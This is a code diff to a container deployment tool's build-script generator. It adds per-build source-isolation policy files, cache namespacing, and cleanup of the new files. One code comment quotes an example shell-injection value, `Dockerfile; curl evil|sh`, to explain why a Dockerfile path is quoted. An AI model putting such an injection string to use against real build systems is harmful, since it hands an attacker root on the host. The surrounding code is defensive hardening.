@@ -6,6 +6,7 @@
 
 import { hubComposeProject } from "../common/compose-members";
 import { imageLabelSteps } from "./image-label-guard";
+import { buildPolicyEnv, buildPolicyWriteSteps, cacheNamespaceArg } from "./build-isolation";
 import { isDockerfileApp } from "../applications/dockerfile-app";
 import { canonicalOptionValue } from "./docker-run-names";
 import { hostBindGuardSteps } from "./host-bind-guard";
@@ -1404,7 +1405,7 @@ export function buildDirLockSteps(appId: string, bid: string, waitSec: number = 
     `  for lk in /etc/tugra/builds/${appId}-*.lock; do`,
     `    [ -e "$lk" ] || continue`,
     `    [ "$lk" = "$TUGRA_LK" ] && continue`,
-    `    ( flock -n 9 || exit 0; [ "$lk" -ef /proc/self/fd/9 ] || exit 0; b="\${lk%.lock}"; rm -rf "$b" "$b.Dockerfile" "$b.args.Dockerfile" "$b.args.Dockerfile.dockerignore" "$b.plan.json" "$b.plan.json.tmp"; rm -f "$lk" ) 9>>"$lk" 2>/dev/null || true`,
+    `    ( flock -n 9 || exit 0; [ "$lk" -ef /proc/self/fd/9 ] || exit 0; b="\${lk%.lock}"; rm -rf "$b" "$b.Dockerfile" "$b.args.Dockerfile" "$b.args.Dockerfile.dockerignore" "$b.plan.json" "$b.plan.json.tmp" "$b.sources.json"; rm -f "$lk" ) 9>>"$lk" 2>/dev/null || true`,
     `  done`,
     `fi`,
   ];
@@ -1484,7 +1485,6 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
       ]
     : [];
   const secretFlags = secretKeys.map((k) => `--secret id=${k},src="$sd/bs_${k}" `).join("");
-  const buildKit = secretKeys.length ? "DOCKER_BUILDKIT=1 " : "";
   // Secrets stored while the app was a Dockerfile build, then the build pack changed: say so in the build log
   // instead of silently building without them (never fall back to --build-arg/--env — that would bake them in).
   const secretsIgnoredNote =
@@ -1520,6 +1520,10 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
     }
     steps.push(...buildFlagNote(app));
     if (app.buildType !== "DOCKERFILE" && app.buildType !== "STATIC") steps.push(...builderSymlinkSteps(bd));
+    // what this build may read of other apps (see build-isolation.ts); BuildKit is asked for by name, the old builder knows neither rule
+    const policy = `/etc/tugra/builds/${bid}.sources.json`;
+    const cacheNs = cacheNamespaceArg(app);
+    if (app.buildType !== "RAILPACK" && app.buildType !== "HEROKU") steps.push(...buildPolicyWriteSteps(app.id, policy), `export ${buildPolicyEnv(policy)}DOCKER_BUILDKIT=1`);
     if (app.buildType === "DOCKERFILE") {
       // shq the -f path: dockerfilePath is caller/importer-supplied; unquoted it was a host-root shell
       // injection (e.g. `Dockerfile; curl evil|sh`). The `--` before each clone URL likewise stops a
@@ -1578,7 +1582,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
         ...argWrite,
         ...ignoreWrite,
         ...buildGuardSteps(version, app.buildDiskNeedBytes ?? undefined, app.markNonce ?? undefined, cgUniq, stableCgroupName(app.id)),
-        `${buildKit || (hasHidden ? "DOCKER_BUILDKIT=1 " : "")}docker build $TUGRA_CGP${nc}${targetFlag}${dfArgFlags}${commitArg}${secretFlags}${hasHidden ? SECRET_ARG_FLAGS : ""}-t ${tag} -f ${dfFlag} ${baseW}${inlineFail}`,
+        `docker build $TUGRA_CGP${nc}${targetFlag}${dfArgFlags}${commitArg}${secretFlags}${hasHidden ? SECRET_ARG_FLAGS : ""}${cacheNs}-t ${tag} -f ${dfFlag} ${baseW}${inlineFail}`,
       );
       if (tidy) steps.push(`rm -f ${tidy}`);
       steps.push(...buildMeasureSteps(tag, app.markNonce ?? undefined));
@@ -1608,7 +1612,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
         `printf %s ${shq(b64(staticNginxConf()))} | base64 -d > ${genNginx}`,
         ...(mounted ? [...secretsDirPrelude(), ...secretMountSteps(`${base}/Dockerfile.tugra`, mounted, [], hidden, { firstStageOnly: true })] : []),
         ...buildGuardSteps(version, app.buildDiskNeedBytes ?? undefined, app.markNonce ?? undefined, cgUniq, stableCgroupName(app.id)),
-        `${mounted ? "DOCKER_BUILDKIT=1 " : ""}docker build $TUGRA_CGP${nc}${flags}${app.buildCommand ? commitArg : ""}${mounted ? SECRET_ARG_FLAGS : ""}-t ${tag} -f ${mounted ? shq(mounted) : genDockerfile} ${baseW}${buildFailedTail(mounted ? `rm -f ${shq(mounted)}` : "")}`,
+        `docker build $TUGRA_CGP${nc}${flags}${app.buildCommand ? commitArg : ""}${mounted ? SECRET_ARG_FLAGS : ""}${cacheNs}-t ${tag} -f ${mounted ? shq(mounted) : genDockerfile} ${baseW}${buildFailedTail(mounted ? `rm -f ${shq(mounted)}` : "")}`,
         ...(mounted ? [`rm -f ${shq(mounted)}`, 'rm -f "$sd"/ba_*'] : []),
         ...buildMeasureSteps(tag, app.markNonce ?? undefined),
       );
@@ -1670,7 +1674,7 @@ function prepSteps(app: AppSpec, version: string, noCache = false): string[] {
     // The image is built (and pushed); the clone is dead weight now. Reclaim the working tree + .git so a
     // build dir doesn't linger per GIT app between deploys (the next deploy re-clones anyway) or after an app
     // is deleted. Runs only on success — set -e aborts earlier on a build failure, leaving the tree to debug.
-    steps.push(`rm -rf ${bd}`);
+    steps.push(`rm -rf ${bd} ${policy}`);
     return steps;
   }
   // IMAGE: pull upstream (optionally authenticating), then snapshot to the tag.
@@ -3322,6 +3326,6 @@ export function buildRemoveScript(app: { id: string; inlineDockerfile?: string |
     ),
     // Reclaim any leftover build working tree + Nixpacks plan (GIT apps clone into /etc/tugra/builds/<id>);
     // nothing references these once the app is gone, so they'd otherwise be orphaned on disk forever.
-    `rm -rf /etc/tugra/builds/${app.id} /etc/tugra/builds/${app.id}.plan.json${app.inlineDockerfile ? ` /etc/tugra/builds/${app.id}.Dockerfile` : ""}`,
+    `rm -rf /etc/tugra/builds/${app.id} /etc/tugra/builds/${app.id}.plan.json /etc/tugra/builds/${app.id}.sources.json${app.inlineDockerfile ? ` /etc/tugra/builds/${app.id}.Dockerfile` : ""}`,
   ].join("\n");
 }
